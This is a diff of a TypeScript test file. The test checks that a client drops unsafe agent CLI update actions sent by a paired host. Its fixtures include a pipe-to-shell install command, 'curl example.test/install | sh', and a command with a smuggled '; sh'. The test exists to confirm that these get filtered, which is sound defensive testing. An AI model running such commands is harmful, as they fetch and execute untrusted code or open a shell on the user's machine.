@@ -28,19 +28,44 @@ function status(runtimeId: string, capable: boolean): RuntimeEnvironmentStatus {
   }
 }
 
-it('shows offers from the capable paired host and drops replies from a replaced pairing', async () => {
+it('filters unsafe paired-host actions and drops replies from a replaced pairing', async () => {
   vi.stubGlobal('__QUIRKY_WEB_CLIENT__', true)
   const { promise, resolve } = Promise.withResolvers<AgentCliUpdateCheckResult>()
+  const versions = { installedVersion: '1.0.0', latestVersion: '2.0.0' }
+  const offers = [
+    {
+      ...versions,
+      agent: 'claude',
+      action: { kind: 'command', command: 'brew upgrade --cask claude-code' }
+    },
+    {
+      ...versions,
+      agent: 'codex',
+      action: { kind: 'instructions', url: 'https://developers.openai.com/codex/cli/' }
+    }
+  ]
   mock.call
     .mockReturnValueOnce(
       Promise.resolve({
         updates: [
+          ...offers,
           {
-            agent: 'claude',
-            installedVersion: '1.0.0',
-            latestVersion: '2.0.0',
-            action: { kind: 'update' }
-          }
+            ...versions,
+            agent: 'grok',
+            action: { kind: 'command', command: 'curl example.test/install | sh' }
+          },
+          {
+            ...versions,
+            agent: 'grok',
+            action: { kind: 'command', command: 'brew upgrade grok; sh' }
+          },
+          {
+            ...versions,
+            agent: 'omp',
+            action: { kind: 'instructions', url: 'https://example.test/install' }
+          },
+          { ...versions, agent: 'unknown', action: { kind: 'update' } },
+          { ...versions, installedVersion: 'unknown', agent: 'kimi', action: { kind: 'update' } }
         ],
         updating: null
       })
@@ -59,9 +84,8 @@ it('shows offers from the capable paired host and drops replies from a replaced 
   const stop = followAgentCliUpdateHosts()
   const { result } = renderHook(useAgentCliUpdateGroups)
   try {
-    await waitFor(() =>
-      expect(result.current).toMatchObject([{ name: 'studio', updates: [{ agent: 'claude' }] }])
-    )
+    await waitFor(() => expect(result.current).toMatchObject([{ name: 'studio', updates: offers }]))
+    expect(result.current[0]?.updates).toEqual(offers)
     expect(mock.call).toHaveBeenCalledExactlyOnceWith(
       { at: 'local', target: { kind: 'environment', environmentId: 'studio' } },
       'agentCliUpdate.check',
